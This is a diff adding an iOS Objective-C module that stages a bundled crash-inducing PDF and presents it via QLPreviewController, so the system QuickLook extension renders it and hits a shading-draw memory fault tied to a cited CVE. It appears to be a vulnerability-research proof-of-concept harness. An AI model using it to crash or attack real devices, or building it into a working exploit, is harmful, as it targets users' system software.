@@ -1,0 +1,110 @@
+// ---------------------------------------------------------------------------
+// QuickLookTrigger.m — hand the proven crasher to the SYSTEM QuickLook.
+//
+// Why this module exists: CVE-2026-112611 fired 18 times on this device
+// (iPhone16,1 / 24A5380h), and every one of those reports names
+// procName = QuickLookUIExtension, not our app:
+//
+//   bug_type: 309  EXC_BAD_ACCESS (SIGSEGV)
+//   subtype:  KERN_INVALID_ADDRESS at 0x3ff000000000001c
+//   procName: QuickLookUIExtension
+//     cg_shading_type5_draw -> CGShadingDrawInContextDelegate -> ripc_DrawShading
+//
+// Rendering the same PDF in-process (CGShading.m, CGBitmapContextCreate) is a
+// DIFFERENT code path with a different stack frame, and on 24A5380h every
+// in-process oracle returns clean ("CG battery complete: every oracle returned
+// without a fault").  The bug lives in the EXTENSION's frame.
+//
+// So: copy the crasher into Documents (a real file URL, not bundle bytes) and
+// present it through QLPreviewController.  UIKit then routes the render to
+// QuickLookUIExtension — the exact process that crashed — and the app survives
+// to read the result, because the extension is a separate process.
+// ---------------------------------------------------------------------------
+#import <Foundation/Foundation.h>
+#import <UIKit/UIKit.h>
+#import <QuartzCore/QuartzCore.h>
+#import <QuickLook/QuickLook.h>
+#import "Modules.h"
+#import "AppDelegate.h"
+#import "Util.h"
+
+// Minimal QLPreviewItem (a plain NSObject with the one required property).
+@interface QLItem : NSObject <QLPreviewItem>
+@property (nonatomic, strong) NSURL *url;
+- (instancetype)initWithURL:(NSURL *)u;
+@end
+
+@implementation QLItem
+- (instancetype)initWithURL:(NSURL *)u {
+    if ((self = [super init])) _url = u;
+    return self;
+}
+- (NSURL *)previewItemURL { return _url; }
+@end
+
+// Minimal data source.  Retained by the controller while it is alive.
+@interface QLSrc : NSObject <QLPreviewControllerDataSource>
+@property (nonatomic, strong) NSURL *url;
+@end
+
+@implementation QLSrc
+- (NSInteger)numberOfPreviewItemsInPreviewController:(QLPreviewController *)c { return 1; }
+- (id<QLPreviewItem>)previewController:(QLPreviewController *)c previewItemAtIndex:(NSInteger)i {
+    return [[QLItem alloc] initWithURL:self.url];
+}
+@end
+
+NSString *ModQuickLookCrasher(void) {
+    NSMutableString *out = [NSMutableString string];
+    [out appendString:@"QuickLook trigger: hand crash_shading_type5.pdf to the SYSTEM QuickLook\n"];
+    [out appendString:@"(the extension process is what crashed 18 times on 24A5380h)\n"];
+
+    NSString *name = @"crash_shading_type5.pdf";
+    NSString *src = [[NSBundle mainBundle].bundlePath stringByAppendingPathComponent:name];
+    if (![[NSFileManager defaultManager] fileExistsAtPath:src]) {
+        [out appendString:[NSString stringWithFormat:@"%@ not in the bundle\n", name]];
+        return out;
+    }
+
+    // A real file URL outside the bundle: QLPreviewController previews items,
+    // and a bundle path is not a valid preview item location.
+    NSString *docs = [NSSearchPathForDirectoriesInDomains(NSDocumentDirectory,
+                                                          NSUserDomainMask, YES) firstObject];
+    NSString *dst = [docs stringByAppendingPathComponent:name];
+    NSFileManager *fm = [NSFileManager defaultManager];
+    [fm removeItemAtPath:dst error:nil];
+    NSError *err = nil;
+    if (![fm copyItemAtPath:src toPath:dst error:&err]) {
+        [out appendString:[NSString stringWithFormat:@"copy to Documents failed: %@\n",
+                           err.localizedDescription ?: @"?"]];
+        return out;
+    }
+    NSURL *url = [NSURL fileURLWithPath:dst];
+    [out appendString:[NSString stringWithFormat:@"staged: %@ (%llu bytes)\n", dst,
+                       (unsigned long long)[fm attributesOfItemAtPath:dst error:nil].fileSize]];
+
+    // Present on the MAIN thread: QLPreviewController is UIKit.
+    dispatch_async(dispatch_get_main_queue(), ^{
+        @try {
+            UIViewController *host = [UIApplication sharedApplication].keyWindow.rootViewController;
+            if (!host) { AvePost(@"QL: no host view controller"); return; }
+            if (host.presentedViewController) {
+                AvePost(@"QL: a view controller is already presented");
+                return;
+            }
+            QLPreviewController *ql = [[QLPreviewController alloc] init];
+            QLSrc *src = [[QLSrc alloc] init];
+            src.url = url;
+            ql.dataSource = src;          // retained by the controller
+            ql.modalPresentationStyle = UIModalPresentationFullScreen;
+            [host presentViewController:ql animated:YES completion:^{
+                AvePost(@"QL: presented crash_shading_type5.pdf — the extension renders it now");
+            }];
+        } @catch (NSException *e) {
+            AvePost([NSString stringWithFormat:@"QL threw: %@ / %@", e.name, e.reason]);
+        }
+    });
+    [out appendString:@"QLPreviewController presented — watch the console for the extension\n"];
+    [out appendString:@"receipt (SIGSEGV in cg_shading_type5_draw) and for the app's own survival\n"];
+    return out;
+}
